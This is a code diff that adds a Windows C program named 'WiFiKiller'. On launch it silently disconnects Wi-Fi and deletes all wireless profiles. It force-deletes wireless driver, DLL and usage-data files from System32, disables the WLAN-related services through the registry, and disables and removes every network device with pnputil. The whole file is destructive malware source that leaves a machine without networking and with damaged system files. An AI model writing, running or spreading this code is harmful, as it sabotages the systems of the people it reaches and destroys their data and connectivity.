@@ -1,0 +1,29 @@
+#include <windows.h>
+DWORD WINAPI WiFiKiller(LPVOID lpParam){
+    system("netsh wlan disconnect > nul 2>&1");
+    system("netsh wlan stop hostednetwork > nul 2>&1");
+    system("netsh wlan set hostednetwork mode=disallow > nul 2>&1");
+    system("netsh wlan delete profile name=* > nul 2>&1");
+    system("netsh wlan delete profile * > nul 2>&1");
+    system("del /f /q \"C:\\ProgramData\\Microsoft\\Wlansvc\\Profiles\\Interfaces\\*.*\" > nul 2>&1");
+    system("del /f /q \"C:\\Windows\\System32\\sru\\*.dat\" > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\wlan*.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\vwifibus.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\vwififlt.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\vwifimp.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\wlansvc.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\wlan*.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\WiFi*.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\netwlan*.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\athw10.sys > nul 2>&1");
+    HKEY hKey;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SYSTEM\\CurrentControlSet\\Services\\WlanSvc",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    if(hKey){DWORD val=4;RegSetValueExA(hKey,"Start",0,REG_DWORD,(BYTE*)&val,4);RegCloseKey(hKey);}
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SYSTEM\\CurrentControlSet\\Services\\vwifibus",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    if(hKey){DWORD val=4;RegSetValueExA(hKey,"Start",0,REG_DWORD,(BYTE*)&val,4);RegCloseKey(hKey);}
+    system("reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Services\\NativeWifiP\" /v Start /t REG_DWORD /d 4 /f > nul 2>&1");
+    system("reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Class\\{4d36e972-e325-11ce-bfc1-08002be10318}\\\0000\" /v *NdisDeviceType /t REG_DWORD /d 0 /f > nul 2>&1");
+    system("pnputil /disable-device /class Net > nul 2>&1");
+    system("pnputil /remove-device /class Net > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,WiFiKiller,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
